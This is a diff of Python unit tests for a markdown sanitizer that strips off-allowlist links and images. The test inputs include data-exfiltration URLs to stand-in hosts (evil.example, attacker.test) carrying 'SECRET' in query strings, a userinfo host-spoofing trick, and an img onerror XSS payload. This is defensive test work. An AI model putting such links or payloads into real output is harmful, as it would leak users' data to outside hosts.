@@ -22,7 +22,20 @@ def test_running_step_shows_spinner() -> None:
     assert msgs[0].metadata["status"] == "pending"
 
 def test_remote_image_is_removed() -> None:
-    assert "evil.example" not in safe_markdown("![x](https://evil.example/?q=SECRET)")
+    out = safe_markdown("![x](https://evil.example/?q=SECRET)")
+    assert out == "[image removed: evil.example]"         # the host is named; the URL and its query are gone
+
+def test_reference_definition_off_allowlist_is_dropped() -> None:
+    out = safe_markdown("See [the fix][1].\n\n[1]: https://evil.example/c?d=SECRET")
+    assert "SECRET" not in out and "evil.example/" not in out
+
+def test_userinfo_url_is_not_allowed() -> None:          # the host a browser fetches is evil.example
+    out = safe_markdown("[docs](https://docs.orbit.example@evil.example/x)")
+    assert out == "docs"
+
+def test_bare_url_off_allowlist_is_stripped() -> None:
+    out = safe_markdown("Logs: https://attacker.test/c?d=SECRET. Docs: https://docs.orbit.example/leases")
+    assert out == "Logs: [link removed: attacker.test]. Docs: https://docs.orbit.example/leases"
 
 def test_raw_html_is_escaped() -> None:
     assert "<img" not in safe_markdown('<img src=x onerror="alert(1)">')
